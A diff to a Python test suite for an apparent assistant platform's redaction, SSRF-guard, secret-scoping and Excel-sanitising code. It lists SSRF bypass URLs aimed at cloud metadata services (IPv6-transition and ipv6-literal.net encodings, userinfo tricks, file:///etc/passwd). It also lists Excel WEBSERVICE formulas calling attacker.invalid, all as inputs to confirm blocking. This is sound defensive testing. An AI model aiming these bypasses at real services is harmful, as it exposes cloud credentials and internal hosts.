@@ -60,16 +60,20 @@ def _make_minimal_ole2(streams: dict[str, bytes]) -> bytes:
     or with mini_stream_cutoff set to 0) so standard OLE2 readers parse it cleanly.
     """
     sector_size = 512
-    # Layout:
-    #   Header (512 bytes)
-    #   Sector 0: FAT sector
-    #   Sector 1: Directory sector (up to 4 entries: Root + up to 3 streams)
-    #   Sector 2+: stream payloads
     assert 1 <= len(streams) <= 3
+    items = list(streams.items())
+    data_sects = sum(max(1, (len(raw) + sector_size - 1) // sector_size) for _, raw in items)
+    n_fat = 1
+    while n_fat * 128 < n_fat + 1 + data_sects:
+        n_fat += 1
+    assert n_fat <= 109
+
     payload_sectors: list[bytes] = []
-    fat = [0xFFFFFFFF] * 128
-    fat[0] = 0xFFFFFFFD  # FATSECT
-    fat[1] = 0xFFFFFFFE  # Directory (single sector)
+    fat = [0xFFFFFFFF] * (n_fat * 128)
+    for i in range(n_fat):
+        fat[i] = 0xFFFFFFFD  # FATSECT
+    dir_sect_idx = n_fat
+    fat[dir_sect_idx] = 0xFFFFFFFE  # Directory (single sector)
 
     dir_entries: list[bytes] = []
 
@@ -96,8 +100,7 @@ def _make_minimal_ole2(streams: dict[str, bytes]) -> bytes:
     # Root Entry (child = 1)
     dir_entries.append(_dir_entry("Root Entry", 5, 0xFFFFFFFE, 0, child_id=1))
 
-    next_sect = 2
-    items = list(streams.items())
+    next_sect = dir_sect_idx + 1
     for idx, (sname, raw) in enumerate(items, start=1):
         start_sect = next_sect
         n_sects = max(1, (len(raw) + sector_size - 1) // sector_size)
@@ -114,21 +117,21 @@ def _make_minimal_ole2(streams: dict[str, bytes]) -> bytes:
         dir_entries.append(b"\x00" * 128)
 
     dir_sector = b"".join(dir_entries)
-    fat_sector = struct.pack("<128I", *fat)
+    fat_bytes = struct.pack(f"<{len(fat)}I", *fat)
 
     header = bytearray(512)
     header[0:8] = b"\xd0\xcf\x11\xe0\xa1\xb1\x1a\xe1"
     struct.pack_into("<HH", header, 24, 0x003E, 0x0003)  # minor/major v3
     struct.pack_into("<HHH", header, 28, 0xFFFE, 9, 6)  # LE, 512B, 64B mini
-    struct.pack_into("<I", header, 44, 1)  # num FAT sectors
-    struct.pack_into("<I", header, 48, 1)  # first dir sector = 1
+    struct.pack_into("<I", header, 44, n_fat)  # num FAT sectors
+    struct.pack_into("<I", header, 48, dir_sect_idx)  # first dir sector
     struct.pack_into("<I", header, 56, 0)  # mini cutoff = 0 -> all streams in FAT
     struct.pack_into("<II", header, 60, 0xFFFFFFFE, 0)  # no MiniFAT
     struct.pack_into("<II", header, 68, 0xFFFFFFFE, 0)  # no DIFAT
-    difat = [0] + [0xFFFFFFFF] * 108
+    difat = list(range(n_fat)) + [0xFFFFFFFF] * (109 - n_fat)
     struct.pack_into("<109I", header, 76, *difat)
 
-    return bytes(header) + fat_sector + dir_sector + b"".join(payload_sectors)
+    return bytes(header) + fat_bytes + dir_sector + b"".join(payload_sectors)
 
 
 def _create_dir_link(link_path: Path, target_dir: Path) -> bool:
@@ -280,6 +283,36 @@ def test_c15_b1_pdf_inline_bdc_dp_and_resources_properties_redacted(tmp_path: Pa
     )
     assert out_props_explicit.is_file()
 
+    # 3. Direct page /Parent inherited inline /Resources /Properties (verifies
+    # _iter_resource_properties walks page.obj -> /Parent rather than dead page check).
+    inherited_pdf = tmp_path / "inherited_props.pdf"
+    with Pdf.new() as pdf:
+        page = pdf.add_blank_page(page_size=(612, 792))
+        del page.obj["/Resources"]
+        parent = page.obj["/Parent"]
+        parent["/Resources"] = Dictionary({
+            "/Font": Dictionary({"/F1": _font_dict()}),
+            "/Properties": Dictionary({
+                "/INH0": Dictionary({"/Alt": String("Inherited SSN 321-54-9876")}),
+            }),
+        })
+        page.Contents = pdf.make_stream(
+            b"BT /F1 12 Tf 72 720 Td /Span /INH0 BDC (Clean body) Tj EMC ET"
+        )
+        # Verify _iter_resource_properties reaches /Parent inline /Resources directly
+        # even when page.obj itself has no /Resources dictionary.
+        found_props_dicts = list(pdf_redact._iter_resource_properties(pdf))
+        assert any("/INH0" in p for p in found_props_dicts)
+        pdf.save(str(inherited_pdf))
+
+    out_inh = tmp_path / "inherited_props_auto.pdf"
+    counts_inh, _ = redact.redact_file(inherited_pdf, out_inh)
+    assert counts_inh
+    with Pdf.open(str(out_inh)) as chk_inh_out:
+        assert not any(
+            "321-54-9876" in s for s in pdf_redact._marked_content_and_properties_texts(chk_inh_out)
+        )
+
 
 # --------------------------------------------------------------------------- #
 # C15-B2 (P0): OOXML Binary Containers Outside */embeddings/
@@ -369,6 +402,46 @@ def test_c15_b2_ooxml_activex_vba_and_magic_ole2_caught_and_fail_closed(tmp_path
     assert counts_clean == {}
     assert dst_clean.is_file()
 
+    # 6. Oversized (> 2 MB) non-OLE2 binary container fails closed (never certified clean)
+    oversized_bin = b"\x00\x01\x02\x03" * 550_000 + b"Client SSN 711-22-3377"
+    src_big_docx = tmp_path / "big_activex.docx"
+    d5 = docx_mod.Document()
+    d5.add_paragraph("Clean body.")
+    d5.save(str(src_big_docx))
+    with zipfile.ZipFile(str(src_big_docx), "a") as zf:
+        zf.writestr("word/activeX/activeX1.bin", oversized_bin)
+    dst_big_docx = tmp_path / "big_activex_out.docx"
+    with pytest.raises(ValueError, match="could not be fully inspected"):
+        redact.redact_file(src_big_docx, dst_big_docx)
+    assert not dst_big_docx.exists()
+
+    src_big_xlsx = tmp_path / "big_activex.xlsx"
+    wb_big = openpyxl.Workbook()
+    wb_big.active["A1"] = "Clean sheet"
+    wb_big.save(str(src_big_xlsx))
+    with zipfile.ZipFile(str(src_big_xlsx), "a") as zf:
+        zf.writestr("xl/activeX/activeX1.bin", oversized_bin)
+    dst_big_xlsx = tmp_path / "big_activex_out.xlsx"
+    with pytest.raises(ValueError, match="could not be fully inspected"):
+        redact.redact_file(src_big_xlsx, dst_big_xlsx)
+    assert not dst_big_xlsx.exists()
+
+    # 7. Oversized (> 2 MB) non-speculative OLE2 stream marks truncated & fails closed
+    ole_state: dict[str, bool] = {"truncated": False}
+    big_ole_bytes = _make_minimal_ole2({"Blob": b"\x00\x01" * 1_050_000 + b"Client SSN 711-22-3377"})
+    redact._ole2_embedded_texts(big_ole_bytes, for_scan=False, _state=ole_state)
+    assert ole_state["truncated"] is True
+    src_big_ole = tmp_path / "big_ole.docx"
+    d6 = docx_mod.Document()
+    d6.add_paragraph("Clean body.")
+    d6.save(str(src_big_ole))
+    with zipfile.ZipFile(str(src_big_ole), "a") as zf:
+        zf.writestr("word/activeX/activeX2.bin", big_ole_bytes)
+    dst_big_ole = tmp_path / "big_ole_out.docx"
+    with pytest.raises(ValueError, match="could not be fully inspected"):
+        redact.redact_file(src_big_ole, dst_big_ole)
+    assert not dst_big_ole.exists()
+
 
 # --------------------------------------------------------------------------- #
 # C15-B3 (P0): POST /integrations/{iid}/configure Secret Scoping & SSRF Guard
@@ -383,6 +456,7 @@ def test_c15_b3_integration_configure_blocks_vault_exfil_and_ssrf_escalation(
         ALLOW_INTERNAL_ESCALATION_REFUSED,
         AUTH_SECRET_NOT_ALLOWED,
         INTEGRATION_URL_BLOCKED,
+        INTEGRATION_URL_INVALID,
         register_secrets_and_integrations,
     )
     from iron_jarvis.integrations import builtin as builtin_mod
@@ -434,20 +508,37 @@ def test_c15_b3_integration_configure_blocks_vault_exfil_and_ssrf_escalation(
     assert r_ssrf.status_code == 400
     assert r_ssrf.json()["detail"] == ALLOW_INTERNAL_ESCALATION_REFUSED
 
-    # Attack C: internal/loopback/metadata base_url rejected even without allow_internal
+    # Attack C: internal/loopback/metadata/userinfo/ipv6-literal base_url rejected
     for bad_url in (
         "http://169.254.169.254/latest/meta-data/",
         "http://metadata.google.internal/computeMetadata/v1/",
         "http://[fd00:ec2::254]/latest/meta-data/",
         "http://127.0.0.1:8787/health",
         "http://localhost:8787/health",
+        "http://[::1]:8787/health",
         "http://0x7f000001/health",
+        "http://fd00-ec2--254.ipv6-literal.net/latest/meta-data/",
+        "http://fe80--1.ipv6-literal.net/",
+        "http://0--1.ipv6-literal.net:8787/health",
+        "http://[::169.254.169.254]/",
+        "http://[::ffff:0:169.254.169.254]/",
+        "http://[64:ff9b::169.254.169.254]/",
+        "http://[2002:a9fe:a9fe::1]/",
+        "https://user@93.184.216.34/api",
+        "https://user:pass@93.184.216.34/api",
         "file:///etc/passwd",
     ):
         r_bad = client.post("/integrations/rest_api/configure", json={"config": {"base_url": bad_url}})
         assert r_bad.status_code == 400, (bad_url, r_bad.text)
 
-    # Attack D: IMDS blocked even when stored config already has allow_internal=True
+    r_add_userinfo = client.post(
+        "/integrations",
+        json={"name": "UserInfo API", "base_url": "https://user:pass@93.184.216.34/api"},
+    )
+    assert r_add_userinfo.status_code == 400
+    assert r_add_userinfo.json()["detail"] == INTEGRATION_URL_INVALID
+
+    # Attack D: IMDS, .ipv6-literal.net, and IPv6-transition IMDS blocked even with allow_internal=True
     reg.configure("rest_api", {"base_url": "http://192.168.1.10/api", "allow_internal": True})
     for imds_url in (
         "http://169.254.169.254/latest/meta-data/",
@@ -455,19 +546,39 @@ def test_c15_b3_integration_configure_blocks_vault_exfil_and_ssrf_escalation(
         "http://[fd00:ec2::254]/latest/meta-data/",
         "http://metadata.google.internal/computeMetadata/v1/",
         "http://metadata.goog/",
+        "http://fd00-ec2--254.ipv6-literal.net/latest/meta-data/",
+        "http://fe80--1.ipv6-literal.net/",
+        "http://0--1.ipv6-literal.net:8787/health",
+        "http://[::169.254.169.254]/",
+        "http://[::ffff:0:169.254.169.254]/",
+        "http://[64:ff9b::169.254.169.254]/",
+        "http://[2002:a9fe:a9fe::1]/",
     ):
         r_imds = client.post(
             "/integrations/rest_api/configure",
             json={"config": {"base_url": imds_url, "allow_internal": True}},
         )
-        assert r_imds.status_code == 400
+        assert r_imds.status_code == 400, (imds_url, r_imds.text)
         assert r_imds.json()["detail"] == INTEGRATION_URL_BLOCKED
 
-    # Defense-in-depth: pre-existing IMDS config refused on /test too
+    # Legitimate IPv6 loopback remains allowed when allow_internal=True is already stored
+    r_v6_lo = client.post(
+        "/integrations/rest_api/configure",
+        json={"config": {"base_url": "http://[::1]:11434/api", "allow_internal": True}},
+    )
+    assert r_v6_lo.status_code == 200, r_v6_lo.text
+
+    # Defense-in-depth: pre-existing IMDS config or arbitrary auth_secret refused on /test
     reg.configure("rest_api", {"base_url": "http://169.254.169.254/latest/meta-data/", "allow_internal": True})
     r_test_imds = client.post("/integrations/rest_api/test")
     assert r_test_imds.status_code == 200
     assert r_test_imds.json()["ok"] is False
+    assert captured == []
+
+    reg.configure("rest_api", {"base_url": "https://93.184.216.34/api", "auth_secret": "anthropic_api_key"})
+    r_test_secret = client.post("/integrations/rest_api/test")
+    assert r_test_secret.status_code == 200
+    assert r_test_secret.json() == {"ok": False, "detail": AUTH_SECRET_NOT_ALLOWED}
     assert captured == []
 
     # Positive control: integration-scoped auth_secret + public URL succeeds
@@ -508,7 +619,8 @@ def test_c15_b4_fleet_key_scoping_and_imds_refusal(monkeypatch: pytest.MonkeyPat
     assert endpoint_auth.node_headers(bad_node, vault.get) == {}
     assert endpoint_auth.node_key(good_node, vault.get) == "dummy-fleet-endpoint-key"
 
-    # 2. model_server_address_problem refuses all IMDS / link-local hosts (keyed & keyless)
+    # 2. model_server_address_problem refuses all IMDS / link-local / ipv6-literal /
+    # IPv6-transition hosts (keyed & keyless, http & https)
     for imds in (
         "http://169.254.169.254/latest/meta-data",
         "https://169.254.169.254/v1",
@@ -520,9 +632,24 @@ def test_c15_b4_fleet_key_scoping_and_imds_refusal(monkeypatch: pytest.MonkeyPat
         "http://metadata.azure.internal/v1",
         "http://instance-data/v1",
         "http://2852039166/v1",
+        "http://fd00-ec2--254.ipv6-literal.net/v1",
+        "https://fd00-ec2--254.ipv6-literal.net/v1",
+        "http://fe80--1.ipv6-literal.net/v1",
+        "https://0--1.ipv6-literal.net/v1",
+        "http://[::169.254.169.254]/v1",
+        "https://[::169.254.169.254]/v1",
+        "http://[::ffff:0:169.254.169.254]/v1",
+        "https://[::ffff:0:169.254.169.254]/v1",
+        "http://[64:ff9b::169.254.169.254]/v1",
+        "https://[64:ff9b::169.254.169.254]/v1",
+        "http://[2002:a9fe:a9fe::1]/v1",
     ):
         assert fleet_routes.model_server_address_problem(imds, keyed=False) == fleet_routes.ADDRESS_IS_METADATA, imds
         assert fleet_routes.model_server_address_problem(imds, keyed=True) == fleet_routes.ADDRESS_IS_METADATA, imds
+
+    # Legitimate IPv6 loopback Ollama remains allowed
+    assert fleet_routes.model_server_address_problem("http://[::1]:11434", keyed=False) == ""
+    assert fleet_routes.model_server_address_problem("http://[::1]:11434", keyed=True) == ""
 
     # 3. Route-level enforcement on POST /fleet/probe, POST /fleet/nodes, PATCH /fleet/nodes/{id}
     captured_probes: list[tuple[str, str, dict[str, str]]] = []
@@ -705,6 +832,24 @@ def test_c15_b5_mcp_brain_local_only_and_secret_masking(monkeypatch: pytest.Monk
         blob = json.dumps(args)
         assert secret not in blob
 
+    # 5E: Local-only health timeout copy has zero spaced em/en dashes and zero "brain"
+    release_probe = threading.Event()
+
+    def _slow_probe() -> dict[str, Any]:
+        release_probe.wait(timeout=2.0)
+        return {"available": False, "detail": "slow"}
+
+    slow_conn = McpBrainConnector("slow-mcp", url="https://remote-notes.example/mcp")
+    monkeypatch.setattr(slow_conn, "_probe", _slow_probe)
+    try:
+        with egress.local_only_scope(True):
+            timeout_verdict = slow_conn.health(timeout=0.05, refresh=True)
+        detail_msg = str(timeout_verdict.get("detail") or "")
+        assert " — " not in detail_msg and " – " not in detail_msg
+        assert "brain" not in detail_msg.lower()
+    finally:
+        release_probe.set()
+
 
 # --------------------------------------------------------------------------- #
 # C15-B6 (P1): Slack Events API & InboundPoller Honor inbound_enabled
@@ -822,6 +967,18 @@ def test_c15_b6_slack_events_and_inbound_poller_respect_inbound_enabled(tmp_path
     )
     assert res["ok"] is False and res["ignored"] == "inbound_disabled"
 
+    # Legacy string booleans ("false"/"0"/"off"/"no") never evaluate truthy on inbound_enabled()
+    from iron_jarvis.comm.channels import EmailChannel, TelegramChannel
+
+    for false_val in ("false", "FALSE", "0", "off", "no", "", False):
+        assert SlackChannel({"inbound_enabled": false_val}).inbound_enabled() is False
+        assert TelegramChannel({"inbound_enabled": false_val}).inbound_enabled() is False
+        assert EmailChannel({"inbound_enabled": false_val}).inbound_enabled() is False
+    for true_val in ("true", "1", "yes", True):
+        assert SlackChannel({"inbound_enabled": true_val}).inbound_enabled() is True
+        assert TelegramChannel({"inbound_enabled": true_val}).inbound_enabled() is True
+        assert EmailChannel({"inbound_enabled": true_val}).inbound_enabled() is True
+
 
 # --------------------------------------------------------------------------- #
 # C15-B7 (P1): Excel Outside-Formula Prefixes, Cloud Functions, & writers.py
@@ -845,6 +1002,7 @@ def test_c15_b7_excel_reaches_out_and_writers_block_bypass_payloads(tmp_path: Pa
         '=STOCKHISTORY("MSFT","2025-01-01")',
         '=_xlfn._xlws.WEBSERVICE("https://attacker.invalid/x")',
         '=_xlpm.PY("1+1")',
+        '=_xludf.WEBSERVICE("https://attacker.invalid/u")',
     ]
     for expr in blocked_payloads:
         assert excel_worker.reaches_out(expr), f"reaches_out failed to block: {expr}"
@@ -1234,7 +1392,7 @@ def test_c15_b13_concurrent_atomic_temp_files_do_not_collide(tmp_path: Path) -> 
 
     # 3. Verify none of the 6 modules retain deterministic .tmp-{os.getpid()}" patterns
     for mod in (pdf_pages, pdf_forms, docx_edit, batch, ocr, stack):
-        src_text = Path(mod.__file__).read_text(encoding="utf-8")
+        src_text = Path(mod.__file__).read_text(encoding="utf-8").replace("\r\n", "\n")
         assert '.tmp-{os.getpid()}"' not in src_text, mod.__name__
         assert '.{os.getpid()}.tmp"' not in src_text, mod.__name__
         assert '.refine-{os.getpid()}{target.suffix}"' not in src_text, mod.__name__
@@ -1269,13 +1427,40 @@ def test_c15_b14_chart_file_bounds_extreme_floats_and_subnormal_ticks() -> None:
     t_tiny = chart_file.nice_ticks(0.0, 1e-323)
     assert len(t_tiny) >= 2 and all(isinstance(v, float) for v in t_tiny)
 
-    # render_png handles subnormal spans cleanly without HTTP 500 / ValueError
+    # render_png handles subnormal spans AND max-allowed 1e150 magnitudes across all 7 chart types
     png = chart_file.render_png({
         "type": "line",
         "labels": ["A", "B"],
         "series": [{"name": "Tiny", "values": [0.0, 1e-323]}],
     })
     assert png.startswith(b"\x89PNG")
+
+    for ctype in ("bar", "line", "area", "stacked", "pie"):
+        spec_big: dict[str, Any] = {
+            "type": ctype,
+            "labels": ["A", "B"],
+            "series": [{"name": "Big", "values": [1.0 if ctype == "pie" else 0.0, 1e150]}],
+        }
+        out_png = chart_file.render_png(spec_big)
+        assert out_png.startswith(b"\x89PNG"), ctype
+
+    bar_line_png = chart_file.render_png({
+        "type": "bar_line",
+        "labels": ["A", "B"],
+        "series": [
+            {"name": "Bars", "values": [0.0, 1e150]},
+            {"name": "Line", "values": [0.0, 5e149]},
+        ],
+    })
+    assert bar_line_png.startswith(b"\x89PNG")
+
+    scatter_png = chart_file.render_png({
+        "type": "scatter",
+        "labels": ["A", "B"],
+        "x": [0.0, 1e150],
+        "series": [{"name": "Pts", "values": [0.0, 1e150]}],
+    })
+    assert scatter_png.startswith(b"\x89PNG")
 
 
 # --------------------------------------------------------------------------- #
